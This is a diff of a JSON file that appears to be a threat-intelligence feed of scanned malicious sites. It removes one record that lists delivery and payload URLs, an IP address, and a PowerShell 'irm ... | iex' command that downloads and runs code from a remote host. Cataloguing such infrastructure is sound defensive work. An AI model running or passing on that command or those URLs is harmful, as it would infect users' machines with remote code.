@@ -1423,29 +1423,5 @@
     ],
     "ReportId": "cmxnk2ccd11u30omliixm42yi",
     "ScannedAt": "2026-12-14T17:37:30.692000+00:00"
-  },
-  {
-    "UrlDomain": "1003477.us34.myftpupload.com",
-    "DeliveryUrl": [
-      "browser.older-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://browser.older-codes.beer/87ec35dd28b5252d"
-    ],
-    "IP": [
-      "160.153.0.148"
-    ],
-    "Related": [
-      {
-        "Value": "https://browser.older-codes.beer/api.php?s=a3946e3ded820e3d2f02885bf63c8a3a176d58bb9403b402",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'browser.older-codes.beer/87ec35dd28b5252d'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browser.older-codes.beer/87ec35dd28b5252d"
-    ],
-    "ReportId": "cmxnf0tc20v620oml3slmk5qp",
-    "ScannedAt": "2026-12-14T15:16:21.319000+00:00"
   }
 ]
